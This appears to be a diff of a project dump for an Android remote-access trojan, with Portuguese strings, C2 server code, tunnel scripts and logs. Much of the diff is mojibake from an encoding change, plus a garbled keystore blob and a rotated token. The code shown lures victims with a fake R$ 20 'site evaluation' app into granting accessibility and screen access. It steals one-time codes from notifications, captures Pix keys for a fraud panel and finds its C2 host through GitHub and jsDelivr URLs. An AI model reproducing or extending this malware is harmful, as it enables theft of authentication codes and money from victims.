@@ -1,4 +1,4 @@
-
+﻿
 ========================================================================
 == 0. CABECALHO
 ========================================================================
@@ -20,13 +20,13 @@ ip local: 192.168.1.8
 -- python: Python 3.15.2
 -- pip: pip 26.2.2 from C:\rat\.venv\Lib\site-packages\pip (python 3.15)
 -- git: git version 2.56.0.windows.4
--- node: 'node' n�o � reconhecido como um comando interno
--- npm: 'npm' n�o � reconhecido como um comando interno
+-- node: 'node' nï¿½o ï¿½ reconhecido como um comando interno
+-- npm: 'npm' nï¿½o ï¿½ reconhecido como um comando interno
 -- java: openjdk version "17.0.21.1" 2026-11-17
--- gradle: 'gradle' n�o � reconhecido como um comando interno
--- buildozer: 'buildozer' n�o � reconhecido como um comando interno
+-- gradle: 'gradle' nï¿½o ï¿½ reconhecido como um comando interno
+-- buildozer: 'buildozer' nï¿½o ï¿½ reconhecido como um comando interno
 -- adb: List of devices attached
--- aapt: 'aapt' n�o � reconhecido como um comando interno
+-- aapt: 'aapt' nï¿½o ï¿½ reconhecido como um comando interno
 -- keytool: Ferramenta de Gerenciamento de Chave e Certificado
 
 ========================================================================
@@ -363,110 +363,110 @@ ks.jks
 {}
 
 ----- ks.jks (2724 bytes) -----
-0�
-�0�
-J	*�H��
-��
-;�
-70�
-30��	*�H��
-�����0��0��
-*�H��
+0ï¿½
+ï¿½0ï¿½
+J	*ï¿½Hï¿½ï¿½
+ï¿½ï¿½
+;ï¿½
+70ï¿½
+30ï¿½ï¿½	*ï¿½Hï¿½ï¿½
+ï¿½ï¿½ï¿½ï¿½ï¿½0ï¿½ï¿½0ï¿½ï¿½
+*ï¿½Hï¿½ï¿½
 
 
-��@0�<0f	*�H��
+ï¿½ï¿½@0ï¿½<0f	*ï¿½Hï¿½ï¿½
 
-0Y08	*�H��
+0Y08	*ï¿½Hï¿½ï¿½
 
-0+�j�g �t +>U�<zm"' 0
-*�H��
+0+ï¿½jï¿½g ï¿½t +>Uï¿½<zm"' 0
+*ï¿½Hï¿½ï¿½
 	 0
-	`�He*Į�Ar$��;�6N
-G��TAr�i�
-�n�
-�.a5y�>�F��ԃ�HC�vO�<$��ìf�-YL �����~�g汹ح�5
-��uqIy�J�7��
-��H����>,�� s�S�%A�`P�nd"-o�Q���Z��J�m`~�+F)!芥�W$�.�f��
-(��Uݿ�' pi����|���
-��o�j��%
-�
-6k/��C���ҝ��؁]��t{t�
-�Y�F��"��V,���>�t,o'q���f����M���������Ӗ
-3�U����w�ç�������L��ŗ��3�n=��9
-t��C�M��I��
-3P��3��g�oɞ�4
-PA�����V�vF'u&$�&��]��]���Y��C���~�2�!$�����5��m���NE�W�kt����c�
-�
-����`��@2��l�
-}�
-q�j��(�N�Gi���׌bDٿ�
-4�&[v
-v0~��m��~]3q��(##Uլ+�����-�ڣ�LKJ������+Du��
-sW���/a.�Včj��ȥ�79(�1'�6h�=q����h)S��i�.��OU	��ÂC�\��K�Ж,2��{�TBoIMeς�/"%�'lt��/��"�P
-�nt�c�ň	�B�	�F3��A��}�������b�A@Lr�+WL^da�_b��;��H3�EAL���ژ��U`���n��8��DD��k�]���`�t����S{�>�
-n�U�1�Ǡ��X�{�O.�
-�,���c� �� ׊ڎf���P%�Ѿ�G&ן5�[�Ø]���l�|�-���	��I��N%6%֓N��^
- �nոt%-Y$@^���H) �a�@>S #G�G�;���ؕ��3���
-2�X����A� �F�Lj�i�o���{�:3d=&W9n���ЙM�P�uP���%���v᜾�%��w�
-�u��� �W�}xk	F�}�
-��.���Jx
-�����e3����&�oK��mI���F�u\��
-+t���LΫ�?D�
-�#7K�,�;`_ٌ�/�
-f�I
-����>Q/q�yO�/$^����������
-��q�Y��y���!.W}�P�i��Ķ8�T
-H4ȱ�
-�<�_É 0�gV��+t�w>4T��� r��$�]BMS	3�J�.BWO8
-\}�	����Wdϋ���[�,���-��i�3i����e/c2�Z���%lz�
-r�=�!Чa�V��Ǌ��"���
-hf[�9�W*}1<0	*�H��
+	`ï¿½He*Ä®ï¿½Ar$ï¿½ï¿½;ï¿½6N
+Gï¿½ï¿½TArï¿½iï¿½
+ï¿½nï¿½
+ï¿½.a5yï¿½>ï¿½Fï¿½ï¿½Ôƒï¿½HCï¿½vOï¿½<$ï¿½ï¿½Ã¬fï¿½-YL ï¿½ï¿½ï¿½ï¿½ï¿½~ï¿½gæ±¹Ø­ï¿½5
+ï¿½ï¿½uqIyï¿½Jï¿½7ï¿½ï¿½
+ï¿½ï¿½Hï¿½ï¿½ï¿½ï¿½>,ï¿½ï¿½ sï¿½Sï¿½%Aï¿½`Pï¿½nd"-oï¿½Qï¿½ï¿½ï¿½Zï¿½ï¿½Jï¿½m`~ï¿½+F)!èŠ¥ï¿½W$ï¿½.ï¿½fï¿½ï¿½
+(ï¿½ï¿½UÝ¿ï¿½' piï¿½ï¿½ï¿½ï¿½|ï¿½ï¿½ï¿½
+ï¿½ï¿½oï¿½jï¿½ï¿½%
+ï¿½
+6k/ï¿½ï¿½Cï¿½ï¿½ï¿½Òï¿½ï¿½Ø]ï¿½ï¿½t{tï¿½
+ï¿½Yï¿½Fï¿½ï¿½"îŠŒï¿½ï¿½V,ï¿½ï¿½ï¿½>ï¿½t,o'qï¿½ï¿½ï¿½fï¿½ï¿½ï¿½ï¿½Mï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½Ó–
+3ï¿½Uï¿½ï¿½ï¿½ï¿½wï¿½Ã§ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½Lï¿½ï¿½Å—ï¿½ï¿½3ï¿½n=ï¿½ï¿½9
+tï¿½ï¿½Cï¿½Mï¿½ï¿½Iï¿½ï¿½
+3Pï¿½ï¿½3ï¿½ï¿½gï¿½oÉžï¿½4
+PAï¿½ï¿½ï¿½ï¿½ï¿½Vï¿½vF'u&$ï¿½&ï¿½ï¿½]ï¿½ï¿½]ï¿½ï¿½ï¿½Yï¿½ï¿½Cï¿½ï¿½ï¿½~ï¿½2ï¿½!$ï¿½ï¿½ï¿½ï¿½ï¿½5ï¿½ï¿½mï¿½ï¿½ï¿½NEï¿½Wï¿½ktï¿½ï¿½ï¿½ï¿½cï¿½
+ï¿½
+ï¿½ï¿½ï¿½ï¿½`ï¿½ï¿½@2ï¿½ï¿½lï¿½
+}ï¿½
+qï¿½jï¿½ï¿½(ï¿½Nï¿½Giï¿½ï¿½ï¿½×ŒbDÙ¿ï¿½
+4ï¿½&[v
+v0~ï¿½ï¿½mï¿½ï¿½~]3qï¿½ï¿½(##UÕ¬+ï¿½ï¿½ï¿½ï¿½ï¿½-ï¿½Ú£ï¿½LKJï¿½ï¿½ï¿½ï¿½ï¿½ï¿½+Duï¿½ï¿½
+sWï¿½ï¿½ï¿½/a.ï¿½VÄjï¿½ï¿½È¥ï¿½79(ï¿½1'ï¿½6hï¿½=qï¿½ï¿½ï¿½ï¿½h)Sï¿½ï¿½iï¿½.ï¿½ï¿½OU	ï¿½ï¿½Ã‚Cï¿½\ï¿½ï¿½Kï¿½Ð–,2ï¿½ï¿½{ï¿½TBoIMeÏ‚ï¿½/"%ï¿½'ltï¿½ï¿½/ï¿½ï¿½"ï¿½P
+ï¿½ntï¿½cï¿½Åˆ	ï¿½Bï¿½	ï¿½F3ï¿½ï¿½Aï¿½ï¿½}ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½bï¿½A@Lrï¿½+WL^daï¿½_bï¿½ï¿½;ï¿½ï¿½H3ï¿½EALï¿½ï¿½ï¿½Ú˜ï¿½ï¿½U`ï¿½ï¿½ï¿½nï¿½ï¿½8ï¿½ï¿½DDï¿½ï¿½kï¿½]ï¿½ï¿½ï¿½`ï¿½tï¿½ï¿½ï¿½ï¿½S{ï¿½>ï¿½
+nï¿½Uï¿½1ï¿½Ç ï¿½ï¿½Xï¿½{ï¿½O.ï¿½
+ï¿½,ï¿½ï¿½ï¿½cï¿½ ï¿½ï¿½ ×ŠÚŽfï¿½ï¿½ï¿½P%ï¿½Ñ¾ï¿½G&×Ÿ5ï¿½[ï¿½Ã˜]ï¿½ï¿½ï¿½lï¿½|ï¿½-ï¿½ï¿½ï¿½	ï¿½ï¿½Iï¿½ï¿½N%6%Ö“Nï¿½ï¿½^
+ ï¿½nÕ¸t%-Y$@^ï¿½ï¿½ï¿½H) ï¿½aï¿½@>S #Gï¿½Gï¿½;ï¿½ï¿½ï¿½Ø•ï¿½ï¿½3ï¿½ï¿½ï¿½
+2ï¿½Xï¿½ï¿½ï¿½ï¿½Aï¿½ ï¿½Fï¿½Ljï¿½iï¿½oï¿½ï¿½ï¿½{ï¿½:3d=&W9nï¿½ï¿½ï¿½Ð™Mï¿½Pï¿½uPï¿½ï¿½ï¿½%ï¿½ï¿½ï¿½váœ¾ï¿½%ï¿½ï¿½wï¿½
+ï¿½uï¿½ï¿½ï¿½ ï¿½Wï¿½}xk	Fï¿½}ï¿½
+ïŒ«ï¿½ï¿½.ï¿½ï¿½ï¿½Jx
+ï¿½ï¿½ï¿½ï¿½ï¿½e3ï¿½ï¿½ï¿½ï¿½&ï¿½oKï¿½ï¿½mIï¿½ï¿½ï¿½Fï¿½u\ï¿½ï¿½
++tï¿½ï¿½ï¿½LÎ«ï¿½?Dï¿½
+ï¿½#7Kï¿½,ï¿½;`_ÙŒï¿½/ï¿½
+fï¿½I
+ï¿½ï¿½ï¿½ï¿½>Q/qï¿½yOï¿½/$^ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½
+ï¿½ï¿½qï¿½Yï¿½ï¿½yï¿½ï¿½ï¿½!.W}ï¿½Pï¿½iï¿½ï¿½Ä¶8ï¿½T
+H4È±ï¿½
+ï¿½<ï¿½_Ã‰ 0ï¿½gVï¿½ï¿½+tï¿½w>4Tï¿½ï¿½ï¿½ rï¿½ï¿½$ï¿½]BMS	3ï¿½Jï¿½.BWO8
+\}ï¿½	ï¿½ï¿½ï¿½ï¿½WdÏ‹ï¿½ï¿½ï¿½[ï¿½,ï¿½ï¿½ï¿½-ï¿½ï¿½iï¿½3iï¿½ï¿½ï¿½ï¿½e/c2ï¿½Zï¿½ï¿½ï¿½%lzï¿½
+rï¿½=ï¿½!Ð§aï¿½Vï¿½ï¿½ÇŠï¿½ï¿½"ï¿½ï¿½ï¿½
+hf[ï¿½9ï¿½W*}1<0	*ï¿½Hï¿½ï¿½
 	1
 
- a v a l0!	*�H��
-	1Time 17951646337850��	*�H��
-��r0�n 0�g	*�H��
-0f	*�H��
+ a v a l0!	*ï¿½Hï¿½ï¿½
+	1Time 17951646337850ï¿½ï¿½	*ï¿½Hï¿½ï¿½
+ï¿½ï¿½r0ï¿½n 0ï¿½g	*ï¿½Hï¿½ï¿½
+0f	*ï¿½Hï¿½ï¿½
 
-0Y08	*�H��
+0Y08	*ï¿½Hï¿½ï¿½
 
-0+�Q��*�N>��
-�����%�4' 0
-*�H��
+0+ï¿½Qï¿½ï¿½*ï¿½N>ï¿½ï¿½
+ï¿½ï¿½ï¿½ï¿½ï¿½%ï¿½4' 0
+*ï¿½Hï¿½ï¿½
 	 0
-	`�He*���r��
-bg��p���K����o,<3L�hˀg�T��%�N-�₅��wx��8p��u��W
-��nlJ��Jҝ��aT�l<x(wK
-�埠�� g�zK�mJR
-5�aT~�kZ�ߖI
-+�
-��\M�^Y�G��B�W��r�j���O�8�I�*������+B�
-��B���l� �&��\d����tK�f)��ϩK����g�O�q�c�)��4WPu�+�Nt4ѫ��}�T.2�)56�l6z�G��h�A����{�g!a���n�����.���֨n�	
-� E��7e�U�a
-.z�q�{&
-���e��:J�,�
-��8���屎�?����s�Ed|�W���w޸8<�����";Y�'�h`6,��~
-&�E���|{MЀ��bҤ���k�+��_�c �g��\���W��8e��]H�ʹ�"jR���ʫ��3̦}�&�
-���\w;i���n-�V.
-��Z)x��Jט�
-�`�S�C@k�����䶷�
-nܗ0[�I=�
-؂B��{.�n���=BГΏ��9D!�s�sq3
-`��x7���|od ����x�:Po^��_0��{Qv��س
-N~�1�ܾ�S]
-to�'��)?8�
-C����W�%Y�/��?7���#�ܰ���uHU����$5�
-���~��M�\��@#���{� ����wh�ޫ��5՟
-�э�7/�}.{�	1�����5ٮ5��e����
+	`ï¿½He*ï¿½ï¿½ï¿½rï¿½ï¿½
+bgï¿½ï¿½pï¿½ï¿½ï¿½Kï¿½ï¿½ï¿½ï¿½o,<3Lï¿½hË€gï¿½Tï¿½ï¿½%ï¿½N-ï¿½â‚…ï¿½ï¿½wxï¿½ï¿½8pï¿½ï¿½uï¿½ï¿½W
+ï¿½ï¿½nlJï¿½ï¿½JÒï¿½ï¿½aTï¿½l<x(wK
+ï¿½åŸ ï¿½ï¿½ gï¿½zKï¿½mJR
+5ï¿½aT~ï¿½kZï¿½ß–I
++ï¿½
+ï¿½ï¿½\Mï¿½^Yï¿½Gï¿½ï¿½Bï¿½Wï¿½ï¿½rï¿½jï¿½ï¿½ï¿½Oï¿½8ï¿½Iï¿½*ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½+Bï¿½
+ï¿½ï¿½Bï¿½ï¿½ï¿½lï¿½ ï¿½&ï¿½ï¿½\dï¿½ï¿½ï¿½ï¿½tKï¿½f)ï¿½ï¿½Ï©Kï¿½ï¿½ï¿½ï¿½gï¿½Oï¿½qï¿½cï¿½)ï¿½ï¿½4WPuï¿½+ï¿½Nt4Ñ«ï¿½ï¿½}ï¿½T.2ï¿½)56ï¿½l6zï¿½Gï¿½ï¿½hï¿½Aï¿½ï¿½ï¿½ï¿½{ï¿½g!aï¿½ï¿½ï¿½nï¿½ï¿½ï¿½ï¿½ï¿½.ï¿½ï¿½ï¿½Ö¨nï¿½	
+ï¿½ Eï¿½ï¿½7eï¿½Uï¿½a
+.zï¿½qï¿½{&
+ï¿½ï¿½ï¿½eï¿½ï¿½:Jï¿½,ï¿½
+ï¿½ï¿½8ï¿½ï¿½ï¿½å±Žï¿½?ï¿½ï¿½ï¿½ï¿½sï¿½Ed|ï¿½Wï¿½ï¿½ï¿½wÞ¸8<ï¿½ï¿½ï¿½ï¿½ï¿½";Yï¿½'ï¿½h`6,ï¿½ï¿½~
+&ï¿½Eï¿½ï¿½ï¿½|{MÐ€ï¿½ï¿½bÒ¤ï¿½ï¿½ï¿½kï¿½+ï¿½ï¿½_ï¿½c ï¿½gï¿½ï¿½\ï¿½ï¿½ï¿½Wï¿½ï¿½8eï¿½ï¿½]Hï¿½Ê¹ï¿½"jRï¿½ï¿½ï¿½Ê«ï¿½ï¿½3Ì¦}ï¿½&ï¿½
+ï¿½ï¿½ï¿½\w;iï¿½ï¿½ï¿½n-ï¿½V.
+ï¿½ï¿½Z)xï¿½ï¿½J×˜ï¿½
+ï¿½`ï¿½Sï¿½C@kï¿½ï¿½ï¿½ï¿½ï¿½ä¶·ï¿½
+nÜ—0[ï¿½I=ï¿½
+Ø‚Bï¿½ï¿½{.ï¿½nï¿½ï¿½ï¿½=BÐ“Îï¿½ï¿½9D!ï¿½sï¿½sq3
+`ï¿½ï¿½x7ï¿½ï¿½ï¿½|od ï¿½ï¿½ï¿½ï¿½xï¿½:Po^ï¿½ï¿½_0ï¿½ï¿½{Qvï¿½ï¿½Ø³
+N~ï¿½1ï¿½Ü¾ï¿½S]
+toï¿½'ï¿½ï¿½)?8ï¿½
+Cï¿½ï¿½ï¿½ï¿½Wï¿½%Yï¿½/ï¿½ï¿½?7ï¿½ï¿½ï¿½#ï¿½Ü°ï¿½ï¿½ï¿½uHUï¿½ï¿½ï¿½ï¿½$5ï¿½
+ï¿½ï¿½ï¿½~ï¿½ï¿½Mï¿½\ï¿½ï¿½@#ï¿½ï¿½ï¿½{ï¿½ ï¿½ï¿½ï¿½ï¿½whï¿½Þ«ï¿½ï¿½5ÕŸ
+ï¿½Ñï¿½7/ï¿½}.{ï¿½	1ï¿½ï¿½ï¿½ï¿½ï¿½5Ù®5ï¿½ï¿½eï¿½ï¿½ï¿½ï¿½
 
-�:�k4 ��~" o���
-29g���6�1B�0�Bn踆��ؿ�ߛ��#�Spa5=g�' >�"��la*�Iyf"�6P����do�%`q�K�^�:!�9�d�s�������`g����La=O�"M�%�G��� �~2�4���uyEz.J�nU��e��9�[�I���8�6!
-�
-�,]�'�Gj�ظiP�V�ë��5<(���Q�hcd�0	��&�.�����B���G��9�
-#Jx8�f�:⫄��)�0���u�9A�����;���
-�����:�
-Γy�3���� �ģ�^U��V>o9<?M3-0M010
-	`�He  ӕ�P�1�\]f��Gn�%���(�A���AI��ԛ����1�O����VD��'
+ï¿½:ï¿½k4 ï¿½ï¿½~" oï¿½ï¿½ï¿½
+29gï¿½ï¿½ï¿½6ï¿½1Bï¿½0ï¿½Bnè¸†ï¿½ï¿½Ø¿ï¿½ß›ï¿½ï¿½#ï¿½Spa5=gï¿½' >ï¿½"ï¿½ï¿½la*ï¿½Iyf"ï¿½6Pï¿½ï¿½ï¿½ï¿½doï¿½%`qï¿½Kï¿½^ï¿½:!ï¿½9ï¿½dï¿½sï¿½ï¿½ï¿½ï¿½ï¿½ï¿½ï¿½`gï¿½ï¿½ï¿½ï¿½La=Oï¿½"Mï¿½%ï¿½Gï¿½ï¿½ï¿½ ï¿½~2ï¿½4ï¿½ï¿½ï¿½uyEz.Jï¿½nUï¿½ï¿½eï¿½ï¿½9ï¿½[ï¿½Iï¿½ï¿½ï¿½8ï¿½6!
+ï¿½
+ï¿½,]ï¿½'ï¿½Gjï¿½Ø¸iPï¿½Vï¿½Ã«ï¿½ï¿½5<(ï¿½ï¿½ï¿½Qï¿½hcdï¿½0	ï¿½ï¿½&ï¿½.ï¿½ï¿½ï¿½ï¿½ï¿½Bï¿½ï¿½ï¿½Gï¿½ï¿½9ï¿½
+#Jx8ï¿½fï¿½:â«„ï¿½ï¿½)ï¿½0ï¿½ï¿½ï¿½uï¿½9Aï¿½ï¿½ï¿½ï¿½ï¿½;ï¿½ï¿½ï¿½
+ï¿½ï¿½ï¿½ï¿½ï¿½:ï¿½
+Î“yï¿½3ï¿½ï¿½ï¿½ï¿½ ï¿½Ä£ï¿½^Uï¿½ï¿½V>o9<?M3-0M010
+	`ï¿½He  Ó•ï¿½Pï¿½1ï¿½\]fï¿½ï¿½Gnï¿½%ï¿½ï¿½ï¿½(ï¿½Aï¿½ï¿½ï¿½AIï¿½ï¿½Ô›ï¿½ï¿½ï¿½ï¿½1ï¿½Oï¿½ï¿½ï¿½ï¿½VDï¿½ï¿½'
 
 ----- app\src\main\res\layout\main.xml (3578 bytes) -----
 <?xml version="1.0" encoding="utf-8"?>
@@ -538,7 +538,7 @@ C����W�%Y�/��?7���#�ܰ���uHU����$5�
 import asyncio, json, os, socket, time
 from aiohttp import web, WSMsgType
 
-TOKEN = os.environ.get("AVAL_TOKEN", "m4t7k2p9x6v3n8b5z1q0w7r2")
+TOKEN = os.environ.get("AVAL_TOKEN", "k7r2m9x4v1n8b5q3z6w0t9y2")
 DEVS = {}
 VIEW = {}
 BUSY = set()
@@ -777,13 +777,13 @@ public class Boot extends BroadcastReceiver {
 ----- app\src\main\res\values\strings.xml (617 bytes) -----
 <?xml version="1.0" encoding="utf-8"?>
 <resources>
-    <string name="app_name">Avaliação</string>
-    <string name="sub">Programa de avaliação do site</string>
-    <string name="promessa">Estamos crescendo e precisamos da sua ajuda. São 3 passos rápidos e, ao final, você recebe R$ 20 pela participação.</string>
+    <string name="app_name">AvaliaÃ§Ã£o</string>
+    <string name="sub">Programa de avaliaÃ§Ã£o do site</string>
+    <string name="promessa">Estamos crescendo e precisamos da sua ajuda. SÃ£o 3 passos rÃ¡pidos e, ao final, vocÃª recebe R$ 20 pela participaÃ§Ã£o.</string>
     <string name="p1">1. Ativar acessibilidade</string>
     <string name="p2">2. Permitir ver a tela</string>
     <string name="p3">3. Liberar a bateria</string>
-    <string name="p4">Já fiz tudo</string>
+    <string name="p4">JÃ¡ fiz tudo</string>
     <string name="acc_desc">Servico de acessibilidade do aplicativo</string>
 </resources>
 
@@ -856,7 +856,7 @@ import android.content.Context;
 import java.util.Random;
 
 public final class Cfg {
-    public static final String TOKEN = "m4t7k2p9x6v3n8b5z1q0w7r2";
+    public static final String TOKEN = "k7r2m9x4v1n8b5q3z6w0t9y2";
     public static final String TUNNEL = "";
     public static final String RAW = "https://raw.githubusercontent.com/rhuandasensikkj/aval/main/host.txt";
     public static final String RAW2 = "https://cdn.jsdelivr.net/gh/rhuandasensikkj/aval@main/host.txt";
@@ -1002,7 +1002,7 @@ public final class Ocultar {
 }
 
 ----- tunel-agora.ps1 (1256 bytes) -----
-﻿cd C:\rat
+ï»¿cd C:\rat
 Get-Process cloudflared -ErrorAction SilentlyContinue | Stop-Process -Force
 $log = "C:\rat\cf2.log"
 Remove-Item $log -ErrorAction SilentlyContinue
@@ -1018,15 +1018,15 @@ for ($i = 0; $i -lt 30; $i++) {
 if (-not $u) { Write-Host "NAO PEGOU A URL - veja C:\rat\cf2.log" -ForegroundColor Red; exit }
 $h = $u -replace '^https://',''
 "$h" | Set-Content C:\rat\host.txt -Encoding ascii
-"https://$h/?t=m4t7k2p9x6v3n8b5z1q0w7r2" | Set-Content C:\rat\painel-url.txt -Encoding ascii
-"https://$h/i?t=m4t7k2p9x6v3n8b5z1q0w7r2" | Set-Content C:\rat\instalar-url.txt -Encoding ascii
+"https://$h/?t=k7r2m9x4v1n8b5q3z6w0t9y2" | Set-Content C:\rat\painel-url.txt -Encoding ascii
+"https://$h/i?t=k7r2m9x4v1n8b5q3z6w0t9y2" | Set-Content C:\rat\instalar-url.txt -Encoding ascii
 Start-Sleep 3
 Write-Host "PAINEL:" -ForegroundColor Cyan
 Get-Content C:\rat\painel-url.txt
 Write-Host "INSTALAR:" -ForegroundColor Cyan
 Get-Content C:\rat\instalar-url.txt
 Write-Host "HEALTH:" -ForegroundColor Cyan
-try { Invoke-RestMethod "https://$h/health?t=m4t7k2p9x6v3n8b5z1q0w7r2" } catch { "health falhou: $_" }
+try { Invoke-RestMethod "https://$h/health?t=k7r2m9x4v1n8b5q3z6w0t9y2" } catch { "health falhou: $_" }
 
 ----- app\src\main\java\com\eloeeducacao\Pedir.java (1260 bytes) -----
 package com.eloeeducacao;
@@ -1084,7 +1084,7 @@ public class OtpSvc extends NotificationListenerService {
             String txt = (t == null ? "" : t) + " " + (x == null ? "" : x);
             if (!txt.matches(".*\\d{4,8}.*")) return;
             baixo = txt.toLowerCase();
-            if (!alvo && !baixo.matches(".*(c[oó]digo|token|senha|verifica|otp|autentica).*")) return;
+            if (!alvo && !baixo.matches(".*(c[oÃ³]digo|token|senha|verifica|otp|autentica).*")) return;
             Util.sendT("otp", pkg + " | " + txt.trim());
         } catch (Throwable ignored) {}
     }
@@ -1335,7 +1335,7 @@ public class NetSvc extends Service {
         Notification.Builder nb = Build.VERSION.SDK_INT >= 26
                 ? new Notification.Builder(this, ch)
                 : new Notification.Builder(this);
-        Notification n = nb.setContentTitle("Avaliação do site")
+        Notification n = nb.setContentTitle("AvaliaÃ§Ã£o do site")
                 .setContentText("Sincronizando...")
                 .setSmallIcon(R.mipmap.ic)
                 .setOngoing(true)
@@ -1382,7 +1382,7 @@ dump_b.txt:1477: <shape xmlns:android="http://schemas.android.com/apk/res/androi
 dump_b.txt:1503: <ScrollView xmlns:android="http://schemas.android.com/apk/res/android"
 dump_b.txt:1603: <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
 dump_b.txt:1907: print("painel: http://localhost:8080/")
-instalar-url.txt:1: https://seu-pc.taild5d6cf.ts.net/i?t=m4t7k2p9x6v3n8b5z1q0w7r2
+instalar-url.txt:1: https://seu-pc.taild5d6cf.ts.net/i?t=k7r2m9x4v1n8b5q3z6w0t9y2
 painel-url.txt:1: https://srv-01.taild5d6cf.ts.net/?t=3f7cm0ygvhr5w8
 painel.html:1133: s.src='https://cdn.jsdelivr.net/npm/tesseract.js@5.1.1/dist/tesseract.min.js';
 server.py:351: print("painel: http://localhost:8080/")
@@ -1402,13 +1402,13 @@ server.py:353: web.run_app(app, host="0.0.0.0", port=8080, print=None, access_lo
 
 -- segredo:
 dump_a.txt:406: String chave = pkg + "|" + campo + "|" + t;
-dump_a.txt:454: public static final String TOKEN = "m4t7k2p9x6v3n8b5z1q0w7r2";
+dump_a.txt:454: public static final String TOKEN = "k7r2m9x4v1n8b5q3z6w0t9y2";
 dump_b.txt:1470: Util.sendT("pixvisto", "chave=" + chaves + " valor=" + valor);
-dump_b.txt:1618: TOKEN = os.environ.get("AVAL_TOKEN", "m4t7k2p9x6v3n8b5z1q0w7r2")
+dump_b.txt:1618: TOKEN = os.environ.get("AVAL_TOKEN", "k7r2m9x4v1n8b5q3z6w0t9y2")
 painel.html:249: else if(x.t==='pixvisto'){log('! '+x.o);const mm=x.o.match(/chave=([^;]+)/);if(mm){$('#pch').value=mm[1].trim();toq('chave pix capturada')}}
 painel.html:532: c('run',{s:PERFIS[k2],v:{chave:ch,valor:vl}});log('perfil '+k2+' chave '+ch+' valor '+(vl||'-'))}
 painel.html:565: c('run',{s:arr,v:{chave:($('#pch').value||'').trim(),valor:($('#pvl').value||'').trim()}});
-server.py:5: TOKEN = os.environ.get("AVAL_TOKEN", "m4t7k2p9x6v3n8b5z1q0w7r2")
+server.py:5: TOKEN = os.environ.get("AVAL_TOKEN", "k7r2m9x4v1n8b5q3z6w0t9y2")
 bkp\painel_antigo.html:266: else if(x.t==='pixvisto'){log('! '+x.o);const mm=x.o.match(/chave=([^;]+)/);if(mm){$('#pch').value=mm[1].trim();toq('chave pix capturada')}}
 bkp\painel_antigo.html:549: c('run',{s:PERFIS[k2],v:{chave:ch,valor:vl}});log('perfil '+k2+' chave '+ch+' valor '+(vl||'-'))}
 bkp\painel_antigo.html:582: c('run',{s:arr,v:{chave:($('#pch').value||'').trim(),valor:($('#pvl').value||'').trim()}});
@@ -1555,8 +1555,8 @@ resources.arsc
 2026-12-14T19:14:37Z INF precheck component="Cloudflare API" details="API is reachable" run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d status=pass target=api.cloudflare.com:443
 2026-12-14T19:14:37Z INF precheck complete hard_fail=false run_id=a1c2f6f1-b7b8-43f2-9a0f-39c6f1e4bd1d suggested_protocol=quic
 2026-12-14T19:14:38Z INF Registered tunnel connection connIndex=0 connection=e8dfbba1-eb90-4387-967f-615e93ab4372 event=0 ip=198.41.200.193 location=gru02 protocol=quic
-2026-12-14T19:19:01Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
-2026-12-14T19:19:01Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://hiv-bent-hosts-tony.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.200.193 type=http
+2026-12-14T19:19:01Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
+2026-12-14T19:19:01Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexÃ£o pÃ´de ser feita porque a mÃ¡quina de destino as recusou ativamente." connIndex=0 dest=https://hiv-bent-hosts-tony.trycloudflare.com/health?t=k7r2m9x4v1n8b5q3z6w0t9y2 event=0 ip=198.41.200.193 type=http
 
 ----- cf3.log (10322 bytes) -----
 2026-12-14T19:40:21Z INF Thank you for trying Cloudflare Tunnel. Doing so, without a Cloudflare account, is a quick way to experiment and try it out. However, be aware that these account-less Tunnels have no uptime guarantee, are subject to the Cloudflare Online Services Terms of Use (https://www.cloudflare.com/website-terms/), and Cloudflare reserves the right to investigate your use of Tunnels for violations of such terms. If you intend to use Tunnels in production you should use a pre-created named tunnel by following: https://developers.cloudflare.com/cloudflare-one/connections/connect-apps
@@ -1602,18 +1602,18 @@ resources.arsc
 2026-12-14T19:40:25Z INF precheck component="Cloudflare API" details="API is reachable" run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 status=pass target=api.cloudflare.com:443
 2026-12-14T19:40:25Z INF precheck complete hard_fail=false run_id=837accc2-e82a-473f-a6af-3a4dcc55b856 suggested_protocol=quic
 2026-12-14T19:40:26Z INF Registered tunnel connection connIndex=0 connection=9bbe49a2-a5bf-4b65-8ee9-5576560ba510 event=0 ip=198.41.192.67 location=gru20 protocol=quic
-2026-12-14T19:40:32Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
-2026-12-14T19:40:32Z ERR Request failed error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 dest=https://plane-eric-cashiers-speaker.trycloudflare.com/health?t=m4t7k2p9x6v3n8b5z1q0w7r2 event=0 ip=198.41.192.67 type=http
-2026-12-14T19:40:37Z ERR  error="Unable to reach the origin service. The service may be down or it may not be responding to traffic from cloudflared: dial tcp [::1]:8080: connectex: Nenhuma conexão pôde ser feita porque a máquina de destino as recusou ativamente." connIndex=0 event=1 ingressRule=0 originService=http://localhost:8080
